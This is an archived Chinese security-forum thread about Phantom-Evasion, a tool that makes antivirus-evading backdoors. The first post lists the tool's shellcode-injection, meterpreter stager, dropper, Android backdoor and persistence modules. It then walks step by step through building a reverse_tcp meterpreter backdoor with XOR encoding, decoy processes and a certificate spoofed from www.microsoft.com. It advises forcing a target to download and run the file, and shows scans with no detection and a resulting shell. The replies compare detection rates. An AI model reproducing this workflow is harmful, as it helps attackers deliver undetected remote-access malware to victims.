@@ -1,0 +1,315 @@
+<!doctype html><html lang="zh-CN"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="referrer" content="no-referrer"><meta http-equiv="Content-Security-Policy" content="default-src 'none'; img-src 'self' file:; style-src 'self' 'unsafe-inline'; script-src 'self'; base-uri 'none'; form-action 'self' file:">
+<title>Phantom-Evasion一个生成绕过大多数反病毒程序的后门程序 · ParrotSec 中文社区</title><link rel="icon" href="../../../uploads/default/original/1X/eb84ebb9b07176c8f852466e6c8b17a1e4495f96.png"><link rel="stylesheet" href="../../../style.css"><script src="../../../base.js"></script>
+</head><body><svg xmlns="http://www.w3.org/2000/svg" style="display:none">
+<symbol id="search" viewBox="0 0 24 24"><circle cx="10" cy="10" r="7.6"/><path d="m16 16 6 6"/></symbol>
+<symbol id="sun" viewBox="0 0 24 24"><circle cx="12" cy="12" r="5"/><path d="M12 1v3m0 16v3M1 12h3m16 0h3M4 4l2 2m12 12 2 2M4 20l2-2M18 6l2-2"/></symbol>
+<symbol id="moon" viewBox="0 0 24 24"><path d="M21 14.5A9.7 9.7 0 0 1 9.5 3 9.5 9.5 0 1 0 21 14.5Z"/></symbol>
+<symbol id="heart" viewBox="0 0 24 24"><path d="M12 21S2 14.6 2 8a5.4 5.4 0 0 1 10-2 5.4 5.4 0 0 1 10 2c0 6.6-10 13-10 13Z"/></symbol>
+<symbol id="reply" viewBox="0 0 24 24"><path d="M5 17a8 8 0 0 1-3-6c0-5 4-8 10-8s10 3.5 10 8-4 8-10 8q-1.5 0-3-.4L4 21Z"/></symbol>
+<symbol id="shuffle" viewBox="0 0 24 24"><path d="M2 5h3c6 0 7 14 13 14h4m-3-3 3 3-3 3M2 19h3c6 0 7-14 13-14h4m-3-3 3 3-3 3"/></symbol></svg><header class="top"><div class="wrap bar"><a class="brand" href="../../../archive.html"><img src="../../../uploads/default/original/1X/505ecd3c18e525c1e7c4433f0c0c98382d1ba53a.png" alt="">ParrotSec<span>中文社区</span></a>
+<form role="search" action="../../../archive.html"><svg aria-hidden="true"><use href="#search"/></svg><input name="q" type="search" aria-label="搜索主题、回复或作者" placeholder="搜索主题、回复或作者" autocomplete="off"></form><button class="mode" aria-label="切换到浅色"><svg aria-hidden="true"><use href="#sun"/></svg></button></div></header><main class="wrap thread"><nav class="crumbs"><a href="../../../archive.html">← 全部主题</a> / <a href="../../../archive.html?cat=7"><i class="dot" style="background:#6694ec"></i>渗透测试相关</a></nav><h1>Phantom-Evasion一个生成绕过大多数反病毒程序的后门程序</h1>
+<div class="summary">2018-12-22　·　4 条回复　·　4,008 次浏览　漏洞利用</div><article id="p1" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/6/61b6fd75312f5e131b51c4488bd0a8d6b4699a7e.jpeg" alt=""><a class="author" href="../../../archive.html?author=StarkChristmas">StarkChristmas</a><time class="stamp">2018-12-22 00:34</time><a href="#p1" class="number">#1</a></div><div class="text"><h1>Phantom-Evasion一个生成绕过大多数反病毒程序的后门程序</h1>
+<h2>项目地址</h2>
+<aside class="onebox">
+<header>
+
+<a href="https://github.com/oddcod3/Phantom-Evasion" rel="noopener noreferrer nofollow ugc">GitHub</a>
+</header>
+<article>
+
+<h3><a href="https://github.com/oddcod3/Phantom-Evasion" rel="noopener noreferrer nofollow ugc">oddcod3/Phantom-Evasion</a></h3>
+<p>Python AV evasion tool capable to generate FUD executable even with the most common 32 bit metasploit payload(exe/elf/dmg/apk) - oddcod3/Phantom-Evasion</p>
+</article>
+
+<div></div>
+</aside>
+<h2>描述</h2>
+<p>Phantom-Evasion是一个用python编写的交互式防病毒逃避工具，即使使用最常见的32位msfvenom有效负载（64位有效负载的较低检测率），也能生成（几乎）FUD可执行文件。该工具的目的是通过使用专注于多态代码和防病毒沙箱检测技术的模块，使得防病毒逃避成为测试者的一项简单任务。从版本1.0开始，Phantom-Evasion还包括一个专门用于持久性和辅助模块的后期开发部分。</p>
+<h2>安装/使用</h2>
+<pre><code>git clone https://github.com/oddcod3/Phantom-Evasion
+</code></pre>
+<pre><code>cd Phantom-Evasion
+</code></pre>
+<pre><code>sudo python phantom-evasion.py
+</code></pre>
+<p>也可以进行源码安装</p>
+<pre><code>sudo chmod +x ./phantom-evasion.py
+</code></pre>
+<pre><code>sudo ./phantom-evasion.py
+</code></pre>
+<p></p><div class=""><a class="photo" href="../../../uploads/default/original/2X/3/345a08a714deffe35b9f47883ec83cd572dfd7c5.png" title="Screenshot at 2018-12-21 23-48-42.png" rel="noopener noreferrer nofollow ugc"><img alt="Screenshot at 2018-12-21 23-48-42" loading="lazy" src="../../../uploads/default/original/2X/3/345a08a714deffe35b9f47883ec83cd572dfd7c5.png" width="663"></a></div>
+<h2>WINDOWS PAYLOADS</h2>
+<p>Windows Shellcode注入模块（C）<br>
+支持Msfvenom Windows有效负载和自定义shellcode</p>
+<p>（&gt;）随机垃圾码和Windows防病毒逃避技术</p>
+<p>（&gt;）提供多字节Xor编码器（参见Multibyte Xor编码器自述文件部分）</p>
+<p>（&gt;）Decoy Processes Spawner可用（参见Decoy Process Spawner部分）</p>
+<p>（&gt;）剥离可执行文件（<a href="https://en.wikipedia.org/wiki/Strip_" rel="noopener noreferrer nofollow ugc">https://en.wikipedia.org/wiki/Strip_</a>(Unix））</p>
+<p>（&gt;）执行时间范围：35-60秒</p>
+<pre><code>Windows Shellcode Injection VirtualAlloc：使用VirtualAlloc，CreateThread，WaitForSingleObject API在内存中注入和执行shellcode。
+
+Windows Shellcode Injection VirtualAlloc NoDirectCall LL / GPA：使用VirtualAlloc，CreateThread，WaitForSingleObject API在内存中注入和执行shellcode。使用LoadLibrary和GetProcAddress API对关键API进行动态加载（无直接调用）。
+
+Windows Shellcode Injection VirtualAlloc NoDirectCall GPA / GMH：使用VirtualAlloc，CreateThread，WaitForSingleObject API在内存中注入和执行shellcode。使用GetModuleHandle和GetProcAddress API对关键API进行动态加载（无直接调用）。
+
+Windows Shellcode Injection HeapAlloc：使用HeapAlloc，HeapCreate，CreateThread，WaitForSingleObject API在内存中注入和执行shellcode。
+
+Windows Shellcode Injection HeapAlloc NoDirectCall LL / GPA：使用HeapCreate，HeapAlloc，CreateThread，WaitForSingleObject API在内存中注入和执行shellcode。使用LoadLibrary和GetProcAddress API对关键API进行动态加载（无直接调用）。
+
+Windows Shellcode Injection HeapAlloc NoDirectCall GPA / GMH：使用HeapCreate，HeapAlloc，CreateThread，WaitForSingleObject API在内存中注入和执行shellcode。使用GetModuleHandle和GetProcAddress API对关键API进行动态加载（无直接调用）。
+
+Windows Shellcode Injection Process注入：使用VirtualAllocEx，WriteProcessMemory，CreateRemoteThread，WaitForSingleObject API将shellcode注入和执行到远程进程内存（默认：OneDrive.exe（x86），explorer.exe（x64））。
+
+Windows Shellcode注入流程注入NoDirectCall LL / GPA：使用VirtualAllocEx，WriteProcessMemory，CreateRemoteThread，WaitForSingleObject API将shellcode注入和执行到远程进程内存（默认：OneDrive.exe（x86），explorer.exe（x64））。使用LoadLibrary和GetProcAddress API对关键API进行动态加载（无直接调用）。
+
+Windows Shellcode注入流程注入NoDirectCall GPA / GMH：使用VirtualAllocEx，WriteProcessMemory，CreateRemoteThread，WaitForSingleObject API将shellcode注入和执行到远程进程内存（默认：OneDrive.exe（x86），explorer.exe（x64））。使用GetModuleHandle和GetProcAddress API对关键API进行动态加载（无直接调用）。
+
+Windows Shellcode注入线程劫持：将shellcode注入远程进程内存并执行它，使用VirtualAllocEx，WriteProcessMemory，Get / SetThreadContext，Suspend / ResumeThread API执行线程执行劫持（默认：OneDrive.exe（x86），explorer.exe（x64））。
+
+Windows Shellcode注入线程劫持LL / GPA：将shellcode注入远程进程内存并执行它，使用VirtualAllocEx，WriteProcessMemory，Get / SetThreadContext，Suspend /执行线程执行劫持（默认：OneDrive.exe（x86），explorer.exe（x64）） ResumeThread API。使用LoadLibrary和GetProcAddress API对关键API进行动态加载（无直接调用）。
+
+Windows Shellcode注入线程劫持GPA / GMH：将shellcode注入远程进程内存并执行它，使用VirtualAllocEx，WriteProcessMemory，Get / SetThreadContext，Suspend /执行线程执行劫持（默认：OneDrive.exe（x86），explorer.exe（x64）） ResumeThread API。使用GetModuleHandle和GetProcAddress API对关键API进行动态加载（无直接调用）。
+</code></pre>
+<h2>Windows Pure C meterpreter stager</h2>
+<p>纯C多态仪表预测器与msfconsole和钴触发信标兼容。（reverse_tcp / reverse_http）</p>
+<p>（&gt;）随机垃圾代码和Windows防病毒逃避技术（&gt;）幻影逃避诱饵程序产生可用（参见幻影逃避诱饵程序产生部分）（&gt;）剥离可执行程序可用（<a href="https://en.wikipedia.org/wiki/Strip_" rel="noopener noreferrer nofollow ugc">https://en.wikipedia.org/wiki/Strip_</a>(Unix） ））（&gt;）执行时间范围：35-60秒</p>
+<pre><code>C meterpreter / reverse_TCP VirtualAlloc（x86 / x64）：用c编写的32/64位windows / meterpreter / reverse_tcp多态stager（需要多个/处理程序监听器，有效负载设置为windows / meterpreter / reverse_tcp（如果是x86） - windows / x64 / meterpreter / reverse_tcp（如果是x64），内存：虚拟）
+
+C meterpreter / reverse_TCP HeapAlloc（x86 / x64）：用c编写的32/64位windows / meterpreter / reverse_tcp多态stager（需要多个/处理程序监听器，有效负载设置为windows / meterpreter / reverse_tcp（如果是x86） - windows / x64 / meterpreter / reverse_tcp（如果是x64），内存：堆）
+
+C meterpreter / reverse_TCP VirtualAlloc NoDirectCall GPAGMH（x86 / x64）：用c编写的32/64位windows / meterpreter / reverse_tcp多态stager（rrequire multi / handler listener，有效负载设置为windows / meterpreter / reverse_tcp（如果是x86） - windows / x64 / meterpreter / reverse_tcp（如果是x64），内存：虚拟，在运行时加载的API）
+
+C meterpreter / reverse_TCP HeapAlloc NoDirectCall GPAGMH（x86 / x64）：用c编写的32/64位windows / meterpreter / reverse_tcp多态stager（需要多个/处理程序监听器，有效负载设置为windows / meterpreter / reverse_tcp（如果是x86） - windows / x64 / meterpreter / reverse_tcp（如果是x64），内存：堆，运行时加载的API）
+
+C meterpreter / reverse_HTTP VirtualAlloc（x86 / x64）：用c编写的32/64位windows / meterpreter / reverse_http多态stager（需要多个/处理程序监听器，有效负载设置为windows / meterpreter / reverse_http（如果是x86） - windows / x64 / meterpreter / reverse_http（如果是x64），内存：虚拟）
+
+C meterpreter / reverse_HTTP HeapAlloc（x86 / x64）：用c编写的32/64位windows / meterpreter / reverse_http多态stager（需要多个/处理程序监听器，有效负载设置为windows / meterpreter / reverse_http（如果是x86） - windows / x64 / meterpreter / reverse_http（如果是x64），内存：堆）
+
+C meterpreter / reverse_HTTP VirtualAlloc NoDirectCall GPAGMH（x86 / x64）：用c编写的32/64位windows / meterpreter / reverse_http多态stager（需要多个/处理程序监听器，有效负载设置为windows / meterpreter / reverse_http（如果是x86） - windows / x64 / meterpreter / reverse_http（如果是x64），在运行时加载的API）
+
+C meterpreter / reverse_HTTP HeapAlloc NoDirectCall GPAGMH（x86 / x64）：用c编写的32/64位windows / meterpreter / reverse_http多态stager（需要多个/处理程序监听器，有效负载设置为windows / meterpreter / reverse_http（如果是x86） - windows / x64 / meterpreter / reverse_http（如果是x64），内存：堆，运行时加载的API）
+
+C meterpreter / reverse_HTTPS VirtualAlloc（x86 / x64）：用c编写的32/64位windows / meterpreter / reverse_http多态stager（需要多个/处理程序监听器，有效负载设置为windows / meterpreter / reverse_https（如果是x86） - windows / x64 / meterpreter / reverse_https（如果是x64），内存：虚拟）
+
+C meterpreter / reverse_HTTPS HeapAlloc（x86 / x64）：用c编写的32/64位windows / meterpreter / reverse_http多态stager（需要多个/处理程序监听器，有效负载设置为windows / meterpreter / reverse_https（如果是x86） - windows / x64 / meterpreter / reverse_https（如果是x64），内存：堆）
+
+C meterpreter / reverse_HTTPS VirtualAlloc NoDirectCall GPAGMH（x86 / x64）：用c编写的32/64位windows / meterpreter / reverse_http多态stager（需要多个/处理程序监听器，有效负载设置为windows / meterpreter / reverse_https（如果是x86） - windows / x64 / meterpreter / reverse_https（如果是x64），在运行时加载的API）
+
+C meterpreter / reverse_HTTPS HeapAlloc NoDirectCall GPAGMH（x86 / x64）：用c编写的32/64位windows / meterpreter / reverse_http多态stager（需要多个/处理程序监听器，有效负载设置为windows / meterpreter / reverse_https（如果是x86） - windows / x64 / meterpreter / reverse_https（如果是x64），内存：堆，运行时加载的API）
+</code></pre>
+<h2>Powershell / Wine-Pyinstaller模块</h2>
+<p>Powershell模块：</p>
+<p>（&gt;）随机垃圾代码和Windows防病毒规避技术（&gt;）诱骗程序Spawner可用（参见幻影逃避诱饵程序产生部分）（&gt;）条带可执行程序可用（<a href="https://en.wikipedia.org/wiki/Strip_" rel="noopener noreferrer nofollow ugc">https://en.wikipedia.org/wiki/Strip_</a>(Unix）） （&gt;）执行时间范围：35-60秒</p>
+<pre><code>Windows Powershell / Cmd Oneliner Dropper：需要用户提供的Powershell / Cmd oneliner有效负载（例如Empire oneliner有效负载）。生成用c编写的Windows powershell / Cmd oneliner dropper。Powershell / Cmd oneliner有效负载使用system（）函数执行。
+
+Windows Powershell Script Dropper：支持msfvenom和自定义PowerShell有效负载。（32位powershell有效负载与64位PowerShell目标不兼容，反之亦然。）生成用c编写的Windows powershell脚本（.ps1）dropper。Powershell脚本有效负载使用system（）函数执行（powershell -executionpolicy bypass -WindowStyle Hidden -Noexit -File“PathTops1script”）。
+</code></pre>
+<h2>Wine-Pyinstaller模块：</h2>
+<p>（&gt;）随机垃圾代码和Windows防病毒规避技术（&gt;）执行时间范围：5-25秒（&gt;）要求在wine中安装python和pyinstaller。</p>
+<pre><code>Windows WinePyinstaller Python Meterpreter
+纯python meterpreter有效载荷。
+
+WinePyinstaller Oneline有效负载滴管
+纯python powershell / cmd oneliner滴管。
+
+使用os.system（）执行Powershell / cmd有效负载。
+</code></pre>
+<h2>LINUX PAYLOADS</h2>
+<p>Linux Shellcode注入模块（C）<br>
+支持Msfvenom linux有效负载和自定义shellcode。</p>
+<p>（&gt;）随机化垃圾码和C防病毒规避技术（&gt;）多字节Xor编码器可用（参见Multibyte Xor编码器自述文件部分）（&gt;）可执行条带可执行文件（<a href="https://en.wikipedia.org/wiki/Strip_" rel="noopener noreferrer nofollow ugc">https://en.wikipedia.org/wiki/Strip_</a> ( Unix））（ &gt;）执行时间范围：20-45秒</p>
+<pre><code>Linux Shellcode Injection HeapAlloc：使用mmap和memcpy在内存中注入和执行shellcode。
+
+Linux Bash Oneliner Dropper：使用system（）函数执行自定义oneliner有效负载。
+</code></pre>
+<h2>OSX PAYLOADS</h2>
+<p>OSX 32位多编码：<br>
+纯msfvenom多编码OSX有效负载。</p>
+<h2>ANDROID PAYLOADS</h2>
+<p>Android Msfvenom Apk smali / baksmali：<br>
+（&gt;）假循环注入（&gt;）转到循环</p>
+<pre><code>Android msfvenom有效负载修改了与apktool重建（也能够apk后门注入）。
+</code></pre>
+<h2>通用PAYLOADS</h2>
+<p>生成与用于运行Phantom-Evasion的操作系统兼容的可执行文件。</p>
+<pre><code>Universal Meterpreter increments-trick
+
+Universal Polymorphic Meterpreter
+
+Universal Polymorphic Oneliner dropper
+</code></pre>
+<h2>POST-EXPLOITATION模块</h2>
+<pre><code>Windows持久性RegCreateKeyExW添加注册表项（C）此模块生成可执行文件，需要将其上载到目标计算机并执行指定文件的完整路径以作为参数添加到启动。
+
+Windows Persistence REG添加注册表项（CMD）此模块生成持久性cmdline有效内容（通过REG.exe添加注册表项）。
+
+Windows持久性保持进程活动此模块生成可执行文件，需要将其上载到目标计算机并执行。使用CreateToolSnapshoot ProcessFirst和ProcessNext检查指定的进程是否每隔X秒活动一次。有用的结合Persistence N.1或N.2（持久性启动Keep进程活动文件，然后启动并保持指定的进程）
+
+Windows Persistence Schtasks cmdline
+
+此模块生成持久性cmdline有效负载（使用Schtasks.exe）。
+
+Windows设置文件属性隐藏
+通过命令行或已编译的可执行文件隐藏文件（SetFileAttributes API）
+</code></pre>
+<h2>如何利用？</h2>
+<h3>进入Phantom-Evasion，如下选择</h3>
+<pre><code>[1]  Windows modules--&gt;[1]  Shellcode Injection--&gt;[4]  Windows Shellcode Injection HeapAlloc(C)--&gt;[1] Msfvenom
+</code></pre>
+<h3>我们输入msfvenom有效载荷</h3>
+<pre><code>windows/meterpreter/reverse_tcp
+</code></pre>
+<h3>输入LHOST和LPORT</h3>
+<pre><code>LHOST：192.168.34.133
+LPORT:4444
+</code></pre>
+<h3>自定义msfvenom选项，我们不填直接回车</h3>
+<h3>编码方式，我们选择[4] x86/xor_dynamic + Triple Multibyte-key xor      (excellent)</h3>
+<h3>输入生成程序的名，是否添加多进程选择‘是’，输入进程数‘1’，</h3>
+<pre><code>[&lt;Payload&gt;] choose how to supply shellcode:
+
+
+[1] Msfvenom
+
+[2] Custom shellcode
+
+[0] Back
+
+
+[&gt;] Please insert option: 1
+
+[&gt;] Please enter msfvenom payload (example: windows/meterpreter/reverse_tcp):windows/meterpreter/reverse_tcp
+
+[&gt;] Please insert LHOST: 192.168.34.133
+
+[&gt;] Please insert LPORT: 4444
+
+[&gt;] Custom msfvenom options(default: blank): 
+
+[&gt;] Encoding step:
+
+[1] x86/xor_dynamic                                   (average)
+
+[2] x86/xor_dynamic + Multibyte-key xor                  (good)
+
+[3] x86/xor_dynamic + Double Multibyte-key xor      (excellent)
+
+[4] x86/xor_dynamic + Triple Multibyte-key xor      (excellent)
+
+
+[&gt;] Please enter options number: 4
+
+[&gt;] Enter output filename: test
+
+[&gt;] Spawn Multiple Processes:
+
+During target-side execution this will cause to spawn a maximum of 4 processes
+consequentialy.
+
+Only the last spawned process will reach the malicious section of code
+while the other decoy processes spawned before will executes only random junk code
+
+[&gt;] Add multiple processes behaviour?(y/n): y
+
+[&gt;] Insert number of decoy processes (integer between 1-3): 1
+
+[&gt;] Generating code...
+
+[-] No platform was selected, choosing Msf::Module::Platform::Windows from the payload
+Found 1 compatible encoders
+Attempting to encode payload with 1 iterations of x86/xor_dynamic
+x86/xor_dynamic succeeded with size 387 (iteration=0)
+x86/xor_dynamic chosen with final size 387
+Payload size: 387 bytes
+Final size of c file: 1650 bytes
+
+[&gt;] Triple-key Xor multibyte encoding...
+
+[Building xor-key (lenght:35]: \xa2\x3b\xa4\x97\x37\x3b\x30\x43\xba\xe3\x70\x6a\x54\xa9\xbe\xa0\x36\x97\xd9\xcc\x81\xc2\x77\x3d\x78\x5c\xaf\xd2\xa4\x82\x95\x2b\xde\x2a\x76
+
+[&gt;] Compiling...
+
+
+[&gt;] Strip 
+
+strip is a GNU utility to "strip" symbols from object files.
+
+This is useful for minimizing their file size, streamlining them for distribution.
+
+It can also be useful for making it more difficult to reverse-engineer the compiled code.
+
+(Lower rate of detection)
+
+
+[&gt;] Strip executable? (y/n):y
+
+[&gt;] Stripping...
+
+
+[&gt;] Sign Executable 
+
+Online Certificate spoofer &amp; Executabe signer (Lower rate of detection)
+
+
+[&gt;] Sign executable? (y/n):y
+
+[&gt;] Insert certificate spoofing target (default: www.microsoft.com:443): 
+|DNS-request| www.microsoft.com 
+|S-chain|-&lt;&gt;-127.0.0.1:1080-&lt;&gt;&lt;&gt;-4.2.2.2:53-&lt;&gt;&lt;&gt;-OK
+|DNS-response| www.microsoft.com is 2.22.93.15
+|S-chain|-&lt;&gt;-127.0.0.1:1080-&lt;&gt;&lt;&gt;-2.22.93.15:443-&lt;&gt;&lt;&gt;-OK
+
+[&gt;] Insert sign software description (default: Notepad Benchmark Util): 
+
+[&gt;] Signing test.exe with osslsigncode...
+
+[&gt;] Succeeded
+
+
+[&lt;&gt;] File saved in Phantom-Evasion folder
+
+[&gt;] Press Enter to continue
+</code></pre>
+<h3>生成代码之后将会输出到Phantom-Evasion目录下</h3>
+<h3>将生成的后门程序，放在apache下，迫使目标下载并执行</h3>
+<p>我们用360进行安全查杀</p>
+<pre><code>360木马查杀扫描日志
+开始时间: 2018-12-22 00:13:46
+扫描用时: 00:00:03
+扫描类型: 自定义扫描
+扫描引擎:360云查杀引擎（本地木马库）  360启发式引擎  QEX脚本查杀引擎 
+扫描文件数: 2
+系统关键位置文件: 0
+系统内存运行模块: 0
+压缩包文件: 0
+安全的文件数: 2
+发现安全威胁: 0
+已处理安全威胁: 0
+
+
+扫描选项
+扫描后自动关机: 否
+扫描模式: 速度最快
+管理员：是
+
+
+扫描内容
+\\vmware-host\Shared Folders\桌面\test.exe
+
+
+白名单设置
+带推广标记的网址导航图标 
+
+
+扫描结果
+未发现安全威胁
+</code></pre>
+<p>ScreenFlow.mp4（附件未公开归档） (6.0 MB)</p>
+<h3>我们拿到virustotal扫一下，23333</h3>
+<p></p><div class=""><a class="photo" href="../../../uploads/default/original/2X/8/85ca02230d1e81fb9c725f27481766624ef66684.jpeg" title="QQ20181222-002414.jpg" rel="noopener noreferrer nofollow ugc"><img alt="QQ20181222-002414" loading="lazy" src="../../../uploads/default/original/2X/8/85ca02230d1e81fb9c725f27481766624ef66684.jpeg" width="690"></a></div>
+<p>后门程序生效后，成功建立会话，拿到shel权限<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/d/db47f266795155e23f98b0caa145350abc244a6f.png" title="Screenshot at 2018-12-22 00-25-01.png" rel="noopener noreferrer nofollow ugc"><img alt="Screenshot at 2018-12-22 00-25-01" loading="lazy" src="../../../uploads/default/original/2X/d/db47f266795155e23f98b0caa145350abc244a6f.png" width="615"></a></div><br>
+<div class=""><a class="photo" href="../../../uploads/default/original/2X/b/bd7f324f3f1aaf0484bffa819440509f736df6b4.png" title="QQ20181222-002556.png" rel="noopener noreferrer nofollow ugc"><img alt="QQ20181222-002556" loading="lazy" src="../../../uploads/default/original/2X/b/bd7f324f3f1aaf0484bffa819440509f736df6b4.png" width="575"></a></div></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>4</span></div></article><article id="p2" class="post"><div class="posthead"><span class="av" aria-hidden="true" style="background:hsl(144 45% 37%)">I</span><a class="author" href="../../../archive.html?author=iRe">iRe</a><time class="stamp">2018-12-22 21:30</time><a href="#p2" class="number">#2</a></div><div class="text"><p>mo拜大佬，有时间研究一下。谢谢分享。</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article><article id="p3" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/6/6c4d52f5b30121acce6a0e4e2d127746b61092d1.jpeg" alt=""><a class="author" href="../../../archive.html?author=Scsui">Scsui</a><time class="stamp">2019-01-21 14:07</time><a href="#p3" class="number">#3</a></div><div class="text"><p>试了一下放到VirusTotal，效果确实好，只有三个指出是木马。但是放到装有360的win10台式机上，就直接当作木马给干掉了。顺带一提，那个后门没有做编码免杀处理，只做了该程序的免杀处理。</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article><article id="p4" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/6/61b6fd75312f5e131b51c4488bd0a8d6b4699a7e.jpeg" alt=""><a class="author" href="../../../archive.html?author=StarkChristmas">StarkChristmas</a><time class="stamp">2019-01-21 14:18</time><a href="#p4" class="number">#4</a></div><div class="text"><p>ok，的确没编码加密，自己不是免杀大佬，没能力直接搞免杀，只能耍耍工具，大佬勿喷</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span><a class="navlink" href="#p3">↩ 回复 #3</a></div></article><article id="p5" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/6/6c4d52f5b30121acce6a0e4e2d127746b61092d1.jpeg" alt=""><a class="author" href="../../../archive.html?author=Scsui">Scsui</a><time class="stamp">2019-01-21 14:38</time><a href="#p5" class="number">#5</a></div><div class="text"><p>。。。我的后门和你的后门做了一样的处理，你的后门一个月前通过360的检测，我的后门现在不行了。说明安全公司已经注意到这个程序的免杀方法并更新，因此我的失效了。还有，我也不是大佬:sweat_smile: ，目前只是个脚本小子罢了，还在学基础。</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span><a class="navlink" href="#p4">↩ 回复 #4</a></div></article>
+<nav class="prevnext"><a href="../../../archive.html?cat=7">← 返回板块</a><a href="#p1">回到首帖 ↑</a></nav></main>
+<dialog aria-label="查看原图"><img alt=""><a target="_blank" rel="noopener">打开原图 ↗</a><button>关闭</button></dialog><footer class="wrap foot"><a href="../../../index.html">parrotsec-cn.org　·　2017 — 2026</a><a href="../../../all.html">主题总目</a><a href="https://github.com/ParrotSec-CN" rel="noopener noreferrer">GitHub ↗</a></footer></body></html>
